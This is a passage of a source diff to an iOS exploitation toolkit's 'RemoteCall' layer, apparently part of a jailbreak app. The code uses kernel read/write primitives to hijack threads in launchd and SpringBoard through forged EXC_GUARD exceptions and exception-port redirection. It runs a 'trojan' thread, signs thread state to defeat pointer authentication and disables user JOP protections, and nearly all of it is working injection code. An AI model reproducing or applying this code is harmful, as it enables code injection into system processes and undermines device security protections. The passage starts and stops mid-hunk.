 // to its object. Launchd's thread list churns constantly — slots read a moment
 // ago may already be freed (threads-zone use-after-free:
@@ -3422,41 +3143,6 @@ static uint64_t rc_pick_preferred_target_thread(uint64_t task, int *outClass)
 // Four cheap reads; narrows the check→write race to microseconds. It cannot
 // eliminate the race outright — inject_guard_exception's snapshot/verify/
 // rollback covers what gets through.
-// iOS 27 (Fluidity duo_milestone.m pre-arm checks):
-//  - options & TH_IN_MACH_EXCEPTION  -> the thread is ALREADY handling a Mach
-//    exception; replying a state onto it corrupts the in-flight exception
-//    (Fluidity RCError 109);
-//  - ast & AST_GUARD                 -> an orphaned guard AST is pending;
-//  - pre-existing exception actions  -> only accepted when the persistent
-//    no-ptrauth provenance bit (thread+0x100 bit0) marks them as ours from a
-//    previous session (Fluidity RCError 59).
-// Returns NULL when the candidate is safe to arm, else a static reason string.
-static const char *rc_prevalidate_arm_candidate(uint64_t thread)
-{
-    uint64_t opts = 0;
-    if (off_thread_options &&
-        thread_read64_checked(thread + off_thread_options, &opts) &&
-        (opts & 0x8000ULL))    // TH_IN_MACH_EXCEPTION
-        return "TH_IN_MACH_EXCEPTION already set";
-    uint32_t ast = 0;
-    if (off_thread_ast &&
-        thread_read_u32_checked(thread + off_thread_ast, &ast) &&
-        (ast & 0x1000U))       // AST_GUARD
-        return "AST_GUARD already set";
-    uint64_t tro = thread_get_t_tro(thread);
-    if (is_kaddr_valid(tro)) {
-        uint64_t actions = 0;
-        if (thread_read64_checked(tro + 0x30ULL, &actions) && actions != 0) {
-            uint64_t flagsQ = 0;
-            bool provenance = thread_read64_checked(thread + RC_THREAD_MACHINE_FLAGS_OFF,
-                                                    &flagsQ) && (flagsQ & 1ULL);
-            if (!provenance)
-                return "pre-existing exception actions without no-ptrauth provenance";
-        }
-    }
-    return NULL;
-}
-
 static bool rc_validate_target_thread(uint64_t thread, uint64_t expectTask)
 {
     if (!is_kaddr_valid(thread)) return false;
@@ -3548,7 +3234,7 @@ static void *rc_firstport_responder_main(void *arg)
         ExceptionMessage stray;
         if (wait_exception(port, &stray, 1000, false)) {
             if (rc_exc_is_own_guard(&stray)) {
-                rc_reply_session_state(&stray, &stray.threadState);
+                rc_reply_with_state(&stray, &stray.threadState);
                 answered++;
                 // Round 19: rate-limited — an unbounded printf per answer is
                 // what turned the 19:58:34 ping-pong into a 4 MB/360 ms log
@@ -3575,7 +3261,7 @@ static void *rc_firstport_responder_main(void *arg)
                    (unsigned long long)stray.codeFirst,
                    (unsigned long long)stray.codeSecond,
                    (unsigned long long)stray.threadState.__pc);
-            rc_reply_session_state(&stray, &stray.threadState);
+            rc_reply_with_state(&stray, &stray.threadState);
             rc_anomalous_port_mark(port);   // round 20
             break;
         }
@@ -3648,7 +3334,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                 if (!sign_state(g_RC_trojanThreadAddr, &st, st.__pc, st.__lr))
                     printf("[RC] teardown drain: trojan restore re-sign failed — "
                            "replying RAW original state (kernel-trap signed)\n");
-                rc_reply_session_state(&stray, &st);
+                rc_reply_with_state(&stray, &st);
                 restoredTrojan = true;
                 n++;
                 printf("[RC] TEARDOWN INVARIANT REPAIR: park trap on %s "
@@ -3667,7 +3353,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                 // sentinel on a port that is seconds from destruction.
                 if (exitAddr && g_RC_trojanThreadAddr &&
                     sign_state(g_RC_trojanThreadAddr, &st, exitAddr, exitAddr)) {
-                    rc_reply_session_state(&stray, &st);
+                    rc_reply_with_state(&stray, &st);
                     exitedSynthetic = true;
                     n++;
                     printf("[RC] TEARDOWN INVARIANT REPAIR: park trap on %s = "
@@ -3710,7 +3396,7 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                    (unsigned long long)stray.codeSecond,
                    (unsigned long long)stray.threadState.__pc);
         }
-        rc_reply_session_state(&stray, &stray.threadState);
+        rc_reply_with_state(&stray, &stray.threadState);
         n++;
     }
     if (n || parked)
@@ -4072,12 +3758,12 @@ static bool rc_dispatch_exit_once(uint64_t funcAddr, int waitMS, const char *wha
     if (!sign_state(g_RC_trojanThreadAddr, &st, funcAddr, funcAddr)) {
         // Cannot sign (KRW lost) — re-park unharmed rather than dispatch a
         // garbage PC (the 17:50:30 class).
-        rc_reply_thread_state(&exc, &exc.threadState, g_RC_callThreadAddr);
+        rc_reply_with_state(&exc, &exc.threadState);
         printf("[RC] round22 exit-dispatch (%s): sign failed — thread re-parked\n",
                what);
         return false;
     }
-    rc_reply_thread_state(&exc, &st, g_RC_callThreadAddr);
+    rc_reply_with_state(&exc, &st);
     return true;
 }
 
@@ -4390,6 +4076,10 @@ static int rc_teardown_verify_zero_parked(const char *where)
 }
 
 void abandon_remote_call(void) {
+    if (remote_call_duo_session_active()) {
+        remote_call_clear_duo_session();
+        return;
+    }
     // Cleanup bypasses the detach gate: it restores/releases threads and is
     // part of the in-flight lifecycle — a pending detach must wait for it.
     remote_call_inflight_begin_ex("abandon", true);
@@ -4436,19 +4126,11 @@ void abandon_remote_call_internal(void) {
     printf("[RC] abandon: residual traps drained=%d (parked repaired: %d) — no "
            "thread left parked in our ports\n",
            drainedAbandon, parkedAbandonFirst + parkedAbandonSecond);
-    // iOS 27 critical-first ordering (live 13:32:52): thread ASTs were already
-    // cleared by rc_teardown_unarm_all above, so put the task-level
-    // EXC_GUARD-DELIVER flag back IMMEDIATELY while KRW is still alive. The
-    // slower verify pass and per-thread JOP restore follow; the background
-    // detach may tear the KRW carrier down at any moment and a lost
-    // task_exc_guard restore leaves SpringBoard delivering guards into our
-    // dead ports (black screen + respawn).
-    rc_liveness_cache_clear();
-    rc_restore_task_exc_guard("abandon");
     rc_teardown_verify_zero_parked("abandon");
-    // iOS 27: put each recorded user-JOP bit back; entries whose task liveness
-    // is UNKNOWN stay in the table for a later retry — never silently dropped.
-    (void)rc_disable_user_jop_restore_all("abandon");
+    // Round 21 (T3): threads un-armed and drained — now put the remote task's
+    // task_exc_guard flags back BEFORE our ports die. KRW is often dead on
+    // this path; the helper then names the residual risk instead of writing.
+    rc_restore_task_exc_guard("abandon");
     rc_armed_snapshot_forget();   // round 10: session gone; nothing of ours armed
     rc_livearm_unregister_owner(rc_current_owner());   // round 20
     rc_anomalous_port_clear(g_RC_firstExceptionPort);  // round 20: before the name dies
@@ -4490,6 +4172,10 @@ void abandon_remote_call_internal(void) {
 }
 
 int destroy_remote_call(void) {
+    if (remote_call_duo_session_active()) {
+        remote_call_clear_duo_session();
+        return 0;
+    }
     // Cleanup bypasses the detach gate: restore must always run (see above).
     remote_call_inflight_begin_ex("destroy", true);
     pthread_once(&g_universal_ipc_mutex_once, init_universal_mutex);
@@ -4504,7 +4190,6 @@ int destroy_remote_call_internal(void) {
     // Round 24: bypass lives in the INTERNAL (see abandon_remote_call_internal
     // for why — the 142628 unsigned-teardown hole was a direct internal call).
     excport_teardown_bypass_begin("destroy");
-    rc_liveness_cache_clear();   // fresh liveness for the teardown writes
     if (g_RC_vphoneBridge) {
         g_RC_vphoneBridge = false;
         g_RC_pid = 0;
@@ -4617,37 +4302,10 @@ int destroy_remote_call_internal(void) {
     // with our AST_GUARD or PARKED at a protocol sentinel after this teardown
     // MUST BE ZERO. Verified with a settle + second drain pass inside.
     rc_teardown_verify_zero_parked("destroy");
-    // iOS 27: clear the exception actions this session installed on every
-    // thread it retargeted (armed candidates, trojan, synthetic) through the
-    // kernel's TRO write path (port 0), so a later genuine fault in the target
-    // never targets our dying/dead port. Best-effort, gated by target liveness.
-    {
-        int cleared = 0, attempted = 0;
-        for (NSNumber *thread in g_RC_threadList) {
-            attempted++;
-            if (rc_clear_thread_exception_actions(thread.unsignedLongLongValue, "destroy"))
-                cleared++;
-        }
-        if (g_RC_trojanThreadAddr) {
-            attempted++;
-            if (rc_clear_thread_exception_actions(g_RC_trojanThreadAddr, "destroy"))
-                cleared++;
-        }
-        if (g_RC_callThreadAddr && g_RC_callThreadAddr != g_RC_trojanThreadAddr) {
-            attempted++;
-            if (rc_clear_thread_exception_actions(g_RC_callThreadAddr, "destroy"))
-                cleared++;
-        }
-        printf("[RC] destroy: exception actions cleared=%d/%d\n", cleared, attempted);
-    }
-    // iOS 27: restore each thread's user JOP-disable bit (kept set for the
-    // session's life — clearing it right after the reply races the kernel's
-    // async exception-reply conversion).
     // Round 21 (T3): threads un-armed and drained — restore the remote task's
     // original task_exc_guard flags before our exception ports die, so a
     // future guard violation in the remote task takes its stock path instead
     // of wedging on a delivery into our dead ports.
-    (void)rc_disable_user_jop_restore_all("destroy");
     rc_restore_task_exc_guard("destroy");
     rc_armed_snapshot_forget();   // round 10: session gone; nothing of ours armed
     rc_livearm_unregister_owner(rc_current_owner());   // round 20
@@ -4694,6 +4352,7 @@ int destroy_remote_call_internal(void) {
 }
 
 bool remote_call_has_local_state(void) {
+    if (remote_call_duo_session_active()) return true;
     return g_RC_vphoneBridge ||
            g_RC_taskAddr ||
            MACH_PORT_VALID(g_RC_firstExceptionPort) ||
@@ -4828,11 +4487,38 @@ struct VMShmem *get_shmem_for_page(uint64_t pageAddr)
 
 bool remote_read(uint64_t src, void *dst, uint64_t size)
 {
+    if (remote_call_duo_session_active()) {
+        NSError *duoError = nil;
+        BOOL ok = krw_duo_general_read(src, dst, (size_t)size, &duoError);
+        if (!ok) {
+            printf("[DUO] read 0x%llx size=%llu failed: %s\n",
+                   (unsigned long long)src, (unsigned long long)size,
+                   duoError.localizedDescription.UTF8String ?: "unknown");
+        }
+        return ok;
+    }
     pthread_once(&g_universal_ipc_mutex_once, init_universal_mutex);
     pthread_mutex_lock(&g_universal_ipc_mutex);
     bool res = remote_read_internal(src, dst, size);
     pthread_mutex_unlock(&g_universal_ipc_mutex);
     return res;
+}
+
+bool remote_read_string(uint64_t src, char *dst, size_t dstSize)
+{
+    if (!dst || dstSize == 0) return false;
+    dst[0] = '\0';
+    if (!src) return false;
+    uint64_t length = do_remote_call_stable(1000, "strlen",
+                                            src, 0, 0, 0, 0, 0, 0, 0);
+    if (!remote_call_last_call_ok()) return false;
+    if (length > dstSize - 1) length = dstSize - 1;
+    if (length && !remote_read(src, dst, length)) {
+        dst[0] = '\0';
+        return false;
+    }
+    dst[length] = '\0';
+    return true;
 }
 
 bool remote_read_internal(uint64_t src, void *dst, uint64_t size)
@@ -4912,6 +4598,16 @@ void remote_hexdump(uint64_t remoteAddr, size_t size)
 
 bool remote_write(uint64_t dst, const void *src, uint64_t size)
 {
+    if (remote_call_duo_session_active()) {
+        NSError *duoError = nil;
+        BOOL ok = krw_duo_general_write(dst, src, (size_t)size, &duoError);
+        if (!ok) {
+            printf("[DUO] write 0x%llx size=%llu failed: %s\n",
+                   (unsigned long long)dst, (unsigned long long)size,
+                   duoError.localizedDescription.UTF8String ?: "unknown");
+        }
+        return ok;
+    }
     pthread_once(&g_universal_ipc_mutex_once, init_universal_mutex);
     pthread_mutex_lock(&g_universal_ipc_mutex);
     bool res = remote_write_internal(dst, src, size);
@@ -5014,7 +4710,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
             }
             if (rc_exc_is_park_trap(&rex)) {
                 g_RC_originalState.__flags = rex.threadState.__flags;
-                rc_reply_session_state(&rex, &g_RC_originalState);
+                rc_reply_with_state(&rex, &g_RC_originalState);
                 printf("[RC] thread restore: trapped %s thread put back from trojan "
                        "loop via original-state reply\n", process);
                 break;
@@ -5022,7 +4718,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
             if (rex.exception == EXC_GUARD) {
                 printf("[RC] thread restore: abort wait released a late EXC_GUARD "
                        "stray with its own state (attempt %d)\n", attempt + 1);
-                rc_reply_session_state(&rex, &rex.threadState);
+                rc_reply_with_state(&rex, &rex.threadState);
                 continue;
             }
             // Init-abort repair is teardown-owned (every caller proceeds to
@@ -5065,7 +4761,7 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
            "for the symmetric teardown drain (no stray-drain here — it dropped "
            "park traps and stranded launchd threads)\n", process);
     if (trapStage == 1 && pendingExc) {
-        rc_reply_session_state(pendingExc, &g_RC_originalState);
+        rc_reply_with_state(pendingExc, &g_RC_originalState);
         printf("[RC] thread restore: trapped %s thread resumed with original state "
                "(first reply)\n", process);
     }
@@ -5112,21 +4808,14 @@ static void rc_restore_trapped_thread_for_abort(mach_port_t port, int trapStage,
 // remaining life (the stop flag never drains). The app may need a restart;
 // the device does not reboot. That trade is the entire point.
 #define RC_INIT_WATCHDOG_SECONDS 12
-
-// Terminus (iOS 27) reads cost 2.5-4.2 s each on the ANE carrier, so the
-// 12 s watchdog / 8 s budget tuned for the socket chain go off while a
-// healthy init is still resolving the target proc or walking its thread
-// list. Live 01:23:20 (Penumbra 29f9e95, 24B5089g): the watchdog fired in
-// the middle of the SpringBoard p_name walk (before any thread was armed),
-// latched "wedged", and every later init was refused for the rest of the
-// session. Scale both limits on Terminus.
-static int rc_init_watchdog_seconds(void) {
-    return terminus_is_supported_ios27() ? 240 : RC_INIT_WATCHDOG_SECONDS;
-}
-
-static uint64_t rc_init_hard_budget_ns(void) {
-    return terminus_is_supported_ios27() ? 120ULL * 1000000000ULL
-                                         : 8ULL * 1000000000ULL;
+// Terminus H12 writes are ANE model loads: a full RemoteCall arm is minutes
+// of work compared with the 12 s DarkSword budget. Keep the system-level
+// safety net, but do not abort a healthy init that is still making progress.
+#define RC_INIT_WATCHDOG_SECONDS_TERMINUS 60
+static int rc_init_watchdog_seconds(void)
+{
+    return terminus_backend_is_active() ? RC_INIT_WATCHDOG_SECONDS_TERMINUS
+                                        : RC_INIT_WATCHDOG_SECONDS;
 }
 
 static _Atomic uint64_t g_rc_init_watchdog_gen = 0;
@@ -5140,10 +4829,6 @@ static _Atomic uint64_t g_rc_init_watchdog_gen = 0;
 #define RC_INIT_WATCH_WEDGED  3ULL
 static _Atomic uint64_t g_rc_init_watch_word = 0;
 static _Atomic bool g_rc_init_wedged = false;
-// Generation of the watchdog armed by the in-flight init_remote_call_internal
-// (0 = not armed). The watchdog is armed only after the target proc, its task
-// and our own task resolved — see rc_init_watchdog_arm().
-static _Atomic uint64_t g_rc_init_current_watch_gen = 0;
 // Review F-01: the watchdog is a fresh pthread with no pushed RemoteCallState,
 // so the g_RC_* macros there resolved to g_RC_defaultState — it drained
 // SpringBoard's ports / restored SpringBoard's flags while a wedged
@@ -5276,7 +4961,7 @@ static void *rc_init_watchdog_main(void *arg) {
     RcInitWatchdogArg wdArg = *(RcInitWatchdogArg *)arg;
     free(arg);
     uint64_t gen = wdArg.gen;
-    const int watchdogSeconds = rc_init_watchdog_seconds();
+    int watchdogSeconds = rc_init_watchdog_seconds();
     for (int i = 0; i < watchdogSeconds; i++) {
         sleep(1);
         if (atomic_load_explicit(&g_rc_init_watchdog_gen, memory_order_acquire) != gen)
@@ -5337,7 +5022,7 @@ static void *rc_init_watchdog_main(void *arg) {
             if (!wait_exception(port, &msg, 100, false)) break;
             if (rc_exc_is_own_guard(&msg)) {
                 // One-shot by construction: resume with the thread's own state.
-                rc_reply_session_state(&msg, &msg.threadState);
+                rc_reply_with_state(&msg, &msg.threadState);
                 printf("[RemoteCall] INIT WATCHDOG: unparked trapped thread on %s "
                        "port (pc=%#llx)\n", portIdx == 0 ? "first" : "second",
                        (unsigned long long)msg.threadState.__pc);
@@ -5348,7 +5033,7 @@ static void *rc_init_watchdog_main(void *arg) {
             // message, then STOP draining this port — the session-state repair
             // those messages may need belongs to the proper teardown drain,
             // which we must not race (round-19 responder semantics).
-            rc_reply_session_state(&msg, &msg.threadState);
+            rc_reply_with_state(&msg, &msg.threadState);
             printf("[RemoteCall] INIT WATCHDOG: answered non-protocol exception "
                    "(exc=%u code=%#llx/%#llx) on %s port once, stopping drain\n",
                    (unsigned)msg.exception,
@@ -5376,40 +5061,6 @@ static void *rc_init_watchdog_main(void *arg) {
     // that writes a panic-full.
     rc_controlled_panic_on_wedge();
     return NULL;
-}
-
-// Arm the last-rites watchdog for THIS init. Called from
-// init_remote_call_internal once the target proc, its task and our own task
-// have resolved (Review P2): on Terminus every kread costs 2.5-4 s, and the
-// SpringBoard p_name walk alone took ~60 s (live 01:23/01:29), so a monitor
-// started before that would count plain lookups against the wedge window and
-// fire a false "wedged" before any target thread is armed. The window now
-// covers exactly the arming / trap phase, which is what can wedge.
-static uint64_t rc_init_watchdog_arm(void) {
-    uint64_t wdGen = atomic_fetch_add_explicit(&g_rc_init_watchdog_gen, 1,
-                                               memory_order_acq_rel) + 1;
-    // R-08: arm this init's decision word before the watchdog can exist.
-    atomic_store_explicit(&g_rc_init_watch_word,
-                          (wdGen << 2) | RC_INIT_WATCH_RUNNING,
-                          memory_order_release);
-    // F-01: hand the watchdog THIS init's state (the session object's _state
-    // is pushed only on this thread), not just the generation.
-    RcInitWatchdogArg *wdArg = malloc(sizeof(*wdArg));
-    pthread_t wdThread;
-    if (wdArg) {
-        wdArg->gen = wdGen;
-        wdArg->st = remote_call_current_state();
-    }
-    if (wdArg && pthread_create(&wdThread, NULL, rc_init_watchdog_main, wdArg) == 0) {
-        pthread_detach(wdThread);
-    } else {
-        free(wdArg);
-        printf("[RemoteCall] INIT WATCHDOG: pthread_create failed — init runs "
-               "WITHOUT the external abort net\n");
-    }
-    atomic_store_explicit(&g_rc_init_current_watch_gen, wdGen,
-                          memory_order_release);
-    return wdGen;
 }
 
 // Review F-25: process-incarnation generation. remote_objc caches remote
@@ -5461,6 +5112,8 @@ static uint64_t rc_process_generation_for(int pid, uint64_t taskAddr)
 
 uint64_t remote_call_current_process_generation(void)
 {
+    if (remote_call_duo_session_active())
+        return krw_duo_general_session_generation();
     return g_RC_processGeneration;
 }
 
@@ -5496,7 +5149,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                "session. Restart the app to continue.\n", process ?: "?");
         log_user("[RUN] Injection channel unavailable: a previous injection "
                  "wedged (the device may reboot on its own — the stuck thread "
-                 "cannot be recovered). Restart Penumbra to continue.\n");
+                 "cannot be recovered). Restart Cyanide to continue.\n");
         remote_call_note_init_failure(RemoteCallInitFailureOther, 0);
         return -1;
     }
@@ -5530,29 +5183,40 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     atomic_fetch_sub_explicit(&g_rc_init_contenders, 1, memory_order_acq_rel);
     if (contenders > 0)
         printf("[RC] INIT SINGLE-FLIGHT: previous init finished — proceeding\n");
-    // The last-rites watchdog is armed later, by init_remote_call_internal
-    // (rc_init_watchdog_arm), once the target proc, its task and our own task
-    // resolved: on Terminus those lookups alone take minutes, and they cannot
-    // wedge a target thread. The monitor therefore only covers the arming /
-    // trap phase.
+    // Arm the last-rites watchdog AFTER winning the mutex (single-flight means
+    // at most one monitor exists; contenders blocked on the mutex above do not
+    // spawn one). Retired by bumping the generation the moment init returns.
+    uint64_t wdGen = atomic_fetch_add_explicit(&g_rc_init_watchdog_gen, 1,
+                                               memory_order_acq_rel) + 1;
+    // R-08: arm this init's decision word before the watchdog can exist.
+    atomic_store_explicit(&g_rc_init_watch_word, (wdGen << 2) | RC_INIT_WATCH_RUNNING,
+                          memory_order_release);
+    // F-01: hand the watchdog THIS init's state (the session object's _state
+    // is pushed only on this thread), not just the generation.
+    RcInitWatchdogArg *wdArg = malloc(sizeof(*wdArg));
+    pthread_t wdThread;
+    if (wdArg) {
+        wdArg->gen = wdGen;
+        wdArg->st = remote_call_current_state();
+    }
+    if (wdArg && pthread_create(&wdThread, NULL, rc_init_watchdog_main, wdArg) == 0) {
+        pthread_detach(wdThread);
+    } else {
+        free(wdArg);
+        printf("[RemoteCall] INIT WATCHDOG: pthread_create failed — init runs "
+               "WITHOUT the external abort net\n");
+    }
     g_RC_processGeneration = 0;
     int rc = init_remote_call_internal(process, useMigFilterBypass);
-    uint64_t wdGen = atomic_load_explicit(&g_rc_init_current_watch_gen,
-                                          memory_order_acquire);
-    atomic_store_explicit(&g_rc_init_current_watch_gen, 0, memory_order_release);
     // R-08: claim completion with the same CAS the watchdog races. Win: the
     // watchdog backs off. Lose: the watchdog already declared this init
     // wedged and owns the abort (stop latch, drain, guard restore) — do not
-    // publish a session into its teardown; report failure instead. No
-    // watchdog was armed (init failed before arming): nothing to claim.
-    bool watchdogOwnsAbort = false;
-    if (wdGen != 0) {
-        uint64_t initExpected = (wdGen << 2) | RC_INIT_WATCH_RUNNING;
-        watchdogOwnsAbort = !atomic_compare_exchange_strong_explicit(
-            &g_rc_init_watch_word, &initExpected,
-            (wdGen << 2) | RC_INIT_WATCH_DONE,
-            memory_order_acq_rel, memory_order_acquire);
-    }
+    // publish a session into its teardown; report failure instead.
+    uint64_t initExpected = (wdGen << 2) | RC_INIT_WATCH_RUNNING;
+    bool watchdogOwnsAbort = !atomic_compare_exchange_strong_explicit(
+        &g_rc_init_watch_word, &initExpected,
+        (wdGen << 2) | RC_INIT_WATCH_DONE,
+        memory_order_acq_rel, memory_order_acquire);
     if (watchdogOwnsAbort) {
         printf("[RemoteCall] INIT WATCHDOG: init returned (rc=%d) after the "
                "watchdog declared it wedged — the watchdog's abort stands; "
@@ -5669,15 +5333,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         remote_call_note_init_failure(RemoteCallInitFailureProcessMissing, 0);
         return -1;
     }
-    // Terminus reads occasionally fail (zeros returned, op-error latched);
-    // the pid read is used for logging/validation only, so retry a zero
-    // instead of treating the process as pid 0 (live 02:01:40).
-    uint32_t targetPid = 0;
-    for (int pidTry = 0; pidTry < 3 && targetPid == 0; pidTry++) {
-        targetPid = kread32(procAddr + off_proc_p_pid);
-        if (targetPid == 0 && pidTry < 2) usleep(20000);
-    }
-    g_RC_targetPid = (int)targetPid;
+    uint32_t targetPid = kread32(procAddr + off_proc_p_pid);
     printf("[RemoteCall] Found %s in kernel (pid=%u) — preparing EXC_GUARD thread hijack.\n", process, targetPid);
     RC_DEBUG("[%s:%d] process: %s, pid: %u\n", __FUNCTION__, __LINE__, process, targetPid);
     g_RC_taskAddr = proc_task(procAddr);
@@ -5697,12 +5353,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     }
     RC_DEBUG("[%s:%d] targetTask=%#llx selfTask=%#llx\n",
              __FUNCTION__, __LINE__, g_RC_taskAddr, selfTask);
-
-    // Review P2: arm the last-rites watchdog only now — proc_find_by_name,
-    // proc_task and task_self are done (on Terminus that is 1-3 minutes of
-    // ANE reads and cannot wedge a target thread). Everything from here to the
-    // first trap is the window the monitor is for.
-    rc_init_watchdog_arm();
 
     mach_port_t firstExceptionPort = create_exception_port();
     mach_port_t secondExceptionPort = create_exception_port();
@@ -5733,7 +5383,10 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         return -1;
     }
 
-    mach_exception_code_t guardCode = (mach_exception_code_t)rc_injected_guard_code();
+    mach_exception_code_t guardCode = 0;
+    EXC_GUARD_ENCODE_TYPE(guardCode, GUARD_TYPE_MACH_PORT);
+    EXC_GUARD_ENCODE_FLAVOR(guardCode, kGUARD_EXC_INVALID_RIGHT);
+    EXC_GUARD_ENCODE_TARGET(guardCode, 0xf503ULL);  // ??? what is 0xf503 value meaning?
 
     uint64_t firstPortAddr = task_get_ipc_port_kobject(selfTask, firstExceptionPort);
     uint64_t secondPortAddr = task_get_ipc_port_kobject(selfTask, secondExceptionPort);
@@ -5844,10 +5497,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // (Round 41: this is now the DEFAULT; the fastkill launchd sessions cap
     // themselves via remote_call_set_next_init_target_threads — 4 since
     // round 46, 2 before.)
-    int armAttempt = 1;
-    int targetInjectedThreadCount = (armAttempt == 1)
-        ? RC_DEFAULT_TARGET_INJECTED_THREADS
-        : RC_FALLBACK_TARGET_INJECTED_THREADS;
+    int targetInjectedThreadCount = RC_DEFAULT_TARGET_INJECTED_THREADS;
     // Round 41: consume a caller-scoped one-shot cap (fastkill launchd
     // sessions arm 4 candidates since round 46 — was 2, but the first-trap
     // wait measured 1–4.8 s on-device; 4 should land in ~0.5–1 s while
@@ -5876,10 +5526,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     uint64_t tInjectStartNs = clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW);
     g_RC_lastInitInjected = 0;
     g_RC_lastInitTrapMs = 0;
-    rc_liveness_cache_clear();
-    // Retry any user-JOP restore left pending by a previous abort; do NOT
-    // blank the table (entries carry their own task/pid).
-    (void)rc_disable_user_jop_restore_all("init-start");
     RC_DEBUG("[%s:%d] Target injected threads: %d\n",
              __FUNCTION__, __LINE__, targetInjectedThreadCount);
 
@@ -5923,7 +5569,14 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // TH_UNINT inside the exception-ports MIG trap — that window is shrunk by
     // the round-30 willResignActive early gate + pre-trap stop checks; this
     // budget bounds everything userspace CAN bound.)
-    const uint64_t kInitHardBudgetNs = rc_init_hard_budget_ns();   // 8 s (120 s on Terminus)
+    // Terminus H12 writes are ANE model loads (~250 ms each), so a single
+    // 8 s budget from the DarkSword fast path aborts a healthy init in the
+    // middle of the tro-dance/injection (the 04:46 run hit it after the
+    // tro-dance but before the first real candidate was armed). Give the
+    // Terminus path more room while keeping the 60 s init watchdog as the
+    // hard upper bound.
+    const uint64_t kInitHardBudgetNs = terminus_backend_is_active()
+        ? 50ULL * 1000000000ULL : 8ULL * 1000000000ULL;
     const uint64_t initStartNs = clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW);
     uint64_t triedThreads[16];
     int triedCount = 0;
@@ -5932,12 +5585,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     ExceptionMessage exc;
     bool gotFirstTrap = false;
 
-    // iOS 27 (lara-f2): deterministic target pick — CPU-active runnable thread
-    // first; the injected guard AST + cpu pending_ast then traps immediately
-    // instead of waiting for an idle launchd thread to hit a guarded port.
-    uint64_t preferredThread = rc_pick_preferred_target_thread(g_RC_taskAddr, NULL);
-    for (armAttempt = 1; armAttempt <= kMaxArmAttempts && !gotFirstTrap; armAttempt++) {
-        rc_liveness_cache_clear();   // one liveness check per arm attempt
+    for (int armAttempt = 1; armAttempt <= kMaxArmAttempts && !gotFirstTrap; armAttempt++) {
         // Round 24: the gate can close between entry and any attempt (a lock /
         // background lands mid-init). Arming is refused deterministically in
         // that state — fail FAST instead of storm-retrying (142628: 3 attempts
@@ -5974,10 +5622,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             return -1;
         }
         uint64_t currThread = firstThread;
-        if (preferredThread && is_kaddr_valid(preferredThread) &&
-            !rc_thread_tried_this_init(triedThreads, triedCount, preferredThread) &&
-            !rc_tried_blacklist_contains(preferredThread))
-            currThread = preferredThread;
         retryCount = 0;
         validThreadCount = 0;
         successThreadCount = 0;
@@ -6082,9 +5726,8 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         // Round 30: hard overall init budget — abort mid-walk with the same
         // symmetric cleanup as a stop request.
         if (clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) - initStartNs > kInitHardBudgetNs) {
-            printf("[RC] init: HARD BUDGET (%llu s) exceeded mid-walk (%d armed, %d "
+            printf("[RC] init: HARD BUDGET (8 s) exceeded mid-walk (%d armed, %d "
                    "candidate(s)) — un-arming and aborting hijack\n",
-                   (unsigned long long)(kInitHardBudgetNs / 1000000000ULL),
                    successThreadCount, validThreadCount);
             for (NSNumber *thread in g_RC_threadList) {
                 clear_guard_exception(thread.unsignedLongLongValue);
@@ -6132,7 +5775,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             }
         }
 
-        const char *preWhy = NULL;
         if (task == g_RC_taskAddr) {
             // Round 10: never arm our OWN leftover synthetic call thread (a
             // previous session's trojan thread, parked in-kernel waiting for
@@ -6170,10 +5812,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             // (panic-full-2026-09-29-215904). Skip silently-ish, write nothing.
             } else if (!rc_validate_target_thread(currThread, g_RC_taskAddr)) {
                 rc_note_walk_skip("pre-arm re-validation", &walkSkips);
-            } else if ((preWhy = rc_prevalidate_arm_candidate(currThread)) != NULL) {
-                printf("[RC] walk: candidate %#llx rejected pre-arm: %s\n",
-                       currThread, preWhy);
-                rc_note_walk_skip(preWhy, &walkSkips);
             // Round 30: re-check stop/gate IMMEDIATELY before the arm trap —
             // the validation above spans KRW reads during which a backgrounding
             // can land (184716: backgrounded 14 ms after the first arm, init
@@ -6186,21 +5824,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
                 printf("[RC] walk: stop/gate landed during candidate validation "
                        "— refusing to arm %#llx; aborting walk\n", currThread);
                 break;
-            } else if (!rc_task_write_gate("init-arm")) {
-                printf("[RC] walk: target task liveness gate refused arming %#llx — "
-                       "aborting this arm attempt\n", currThread);
-                break;
-            } else if (!rc_disable_user_jop(currThread)) {
-                printf("[RC] walk: user JOP-disable failed on thread %#llx — not arming\n",
-                       currThread);
-                if (!validThreadCount) {
-                    printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
-                    firstThread = retry_first_thread(useMigFilterBypass);
-                    currThread = firstThread;
-                    retryCount++;
-                    continue;
-                }
-                validThreadCount++;
             } else if (!set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass)) {
                 printf("[%s:%d] Set exception port on thread:0x%llx failed\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
                 if (!validThreadCount) {
@@ -6211,32 +5834,9 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
                     continue;
                 }
                 validThreadCount++;
-            } else if (!rc_verify_guard_action(currThread, g_RC_firstExceptionPort)) {
-                printf("[RC] walk: exception action verify FAILED on thread %#llx — "
